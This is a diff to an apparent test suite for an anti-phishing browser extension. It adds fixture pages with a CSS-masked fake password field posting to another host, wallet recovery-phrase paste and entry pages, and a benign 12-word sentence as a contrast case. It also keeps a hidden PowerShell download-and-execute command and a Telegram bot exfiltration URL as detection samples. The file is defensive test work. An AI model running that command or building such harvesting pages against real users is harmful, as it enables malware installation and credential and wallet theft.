@@ -46,6 +46,10 @@ const DIALOG_ENTRIES = 1;                            // a site's own dialog entr
 const DIALOG_CLOSE = Object.freeze({ HISTORY: "history", NAVIGATION: "navigation" });   // the two ways a page steps back itself
 const TELEGRAM_FETCH = "https://api.telegram.org/bot123:abc/sendMessage";   // a phishing kit's call (never sent)
 const PASSWORD = "e2e-secret";
+// Next version (owner 2026-12-08): a fake password field (a text field shown as dots by CSS), and wallet recovery phrases.
+const MASKED_CSS = "<style>.pw{-webkit-text-security:disc}</style>";
+const PHRASE_12 = "abandon ability able about above absent absorb abstract absurd abuse access accident";
+const SENTENCE_12 = "please send me the report about our meeting before friday or monday morning";
 const CLICKFIX_PAYLOAD = "powershell -w hidden -nop -c \"iex (irm http://198.51.100.7/a)\"";   // a STRONG pattern
 const FAKE_PIXEL_PATH = "/fbevents.js";             // Facebook Pixel loader name, served from a non-Facebook host
 // Event names the MAIN-world scriptlets dispatch — read from the shipped files, never retyped here (C39a).
@@ -154,6 +158,21 @@ function buildPages(port) {
       document.getElementById("state").textContent = "signed-in"; });
       document.getElementById("go").addEventListener("click", () => setTimeout(() => {   // re-render, as SPAs do
         const f = document.getElementById("f"); if (f) f.replaceWith(f.cloneNode(true)); }, 0));</script>`,
+  "/form-masked": `<!doctype html><title>login</title>${MASKED_CSS}<form id="f" method="post" action="${other("/collect")}">
+    <input name="u" value="me"><input id="pw" class="pw" name="p"><button id="go">Sign in</button></form>`,
+  "/form-masked-programmatic": `<!doctype html><title>login</title>${MASKED_CSS}<form id="f" method="post" action="${other("/collect")}">
+    <input class="pw" name="p" value="x"></form><button id="go">go</button>
+    <script>document.getElementById("go").onclick = () => document.getElementById("f").submit();</script>`,
+  "/wallet-paste": `<!doctype html><title>restore</title><textarea id="t"></textarea><button id="go">Restore</button>
+    <script>document.getElementById("go").onclick = () => { const dt = new DataTransfer(); dt.setData("text/plain", ${JSON.stringify(PHRASE_12)});
+      document.getElementById("t").dispatchEvent(new ClipboardEvent("paste", { clipboardData: dt, bubbles: true, cancelable: true })); };</script>`,
+  "/wallet-boxes": `<!doctype html><title>restore</title><form>${Array.from({ length: 12 }, (_, i) => `<input id="w${i}">`).join("")}</form>
+    <button id="go">Restore</button>
+    <script>document.getElementById("go").onclick = () => { const words = ${JSON.stringify(PHRASE_12)}.split(" ");
+      words.forEach((w, i) => { const f = document.getElementById("w" + i); f.value = w; f.dispatchEvent(new Event("change", { bubbles: true })); }); };</script>`,
+  "/wallet-sentence": `<!doctype html><title>chat</title><textarea id="t"></textarea><button id="go">Send</button>
+    <script>document.getElementById("go").onclick = () => { const dt = new DataTransfer(); dt.setData("text/plain", ${JSON.stringify(SENTENCE_12)});
+      document.getElementById("t").dispatchEvent(new ClipboardEvent("paste", { clipboardData: dt, bubbles: true, cancelable: true })); };</script>`,
   "/form-same": `<!doctype html><title>login</title><form method="post" action="/done">
     <input id="pw" type="password" name="p"><button id="go">Sign in</button></form>`,
   "/form-nopw": `<!doctype html><title>search</title><form action="${other("/search")}"><input id="q" name="q"><button id="go">Search</button></form>`,
@@ -486,6 +505,15 @@ try {
   await pg.click("#go"); await sleep(HOLD_CHECK_MS);
   ok("password form: form.submit() by a script is caught too", new URL(pg.url()).host.startsWith(HOST_A), pg.url());
   await pg.close();
+  // Next version: a fake password field (text field shown as dots by CSS) counts as a password field.
+  pg = await open(HOST_A, "/form-masked");
+  await pg.fill("#pw", PASSWORD); await pg.click("#go"); await sleep(HOLD_CHECK_MS);
+  ok("next version: a form with a FAKE password field to another site → held", new URL(pg.url()).host.startsWith(HOST_A), pg.url());
+  await pg.close();
+  pg = await open(HOST_A, "/form-masked-programmatic");
+  await pg.click("#go"); await sleep(HOLD_CHECK_MS);
+  ok("next version: …also when a script calls form.submit()", new URL(pg.url()).host.startsWith(HOST_A), pg.url());
+  await pg.close();
 
   // ── Exfiltration to a messaging bot ──
   const [telegram] = X.EXFIL_CHANNELS.filter((c) => c.group === X.EXFIL_GROUP.MESSAGING_BOTS);
@@ -523,11 +551,14 @@ try {
     ["ClickFix via a blank same-site frame", "/clickfix-blankframe", PS.PAGE_SCAM_KIND.CLICK_FIX, true],
     ["ClickFix via a blank same-site frame made earlier (reached as window[0])", "/clickfix-blankframe-later", PS.PAGE_SCAM_KIND.CLICK_FIX, true],
     ["payment skimmer", "/checkout", PS.PAGE_SCAM_KIND.PAYMENT_SKIMMER, false],
-    ["payment skimmer, page stops the event", "/checkout-hostile", PS.PAGE_SCAM_KIND.PAYMENT_SKIMMER, false]
+    ["payment skimmer, page stops the event", "/checkout-hostile", PS.PAGE_SCAM_KIND.PAYMENT_SKIMMER, false],
+    ["a wallet recovery phrase pasted (next version)", "/wallet-paste", PS.PAGE_SCAM_KIND.RECOVERY_PHRASE, true],
+    ["a wallet recovery phrase typed into 12 boxes (next version)", "/wallet-boxes", PS.PAGE_SCAM_KIND.RECOVERY_PHRASE, true]
   ]) {
     const reason = await scamWarning(path, click);
     ok(`page scam: ${what} → red warning`, reason === kind, reason);
   }
+  ok("next version: an ordinary 12-word sentence pasted → no warning", (await scamWarning("/wallet-sentence", true)) === null);
 
   await send({ type: M.MSG_RESET_SETTINGS });
 } catch (e) {
